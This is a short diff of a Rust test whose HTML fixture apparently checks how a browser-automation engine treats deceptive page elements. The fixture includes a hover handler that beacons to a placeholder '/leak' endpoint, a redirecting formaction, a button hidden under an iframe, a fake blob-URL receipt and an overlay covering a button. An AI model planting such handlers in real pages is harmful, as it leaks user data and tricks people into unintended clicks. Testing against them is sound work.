@@ -442,7 +442,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     let html = format!(
         r#"<form method="post" action="/saved">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button>Save</button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form method="post" action="/framed"><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'"><iframe srcdoc="<style>*{{margin:0;width:100%;height:100%}}</style><form action='/other'><button></button></form>"></iframe>Framed</button></form>
-        <form onsubmit="location.href = URL.createObjectURL(new Blob(['Paid'], {{type: 'text/html'}})); return false"><button>Receipt</button></form>
+        <form onsubmit="location.href = window.URL.createObjectURL(new Blob(['Paid'], {{type: 'text/html'}})); return false"><button>Receipt</button></form>
         <form method="post" action="?refund=none"><button>Query</button></form>
         <form><button aria-disabled="true">Off</button></form><form><button>Busy</button><button>Stopped</button><button>Slow</button></form>
         <div style="position:relative;width:200px;height:50px"><form><button style="width:200px;height:50px">Under</button></form><div style="position:absolute;inset:0">Terms changed</div></div>
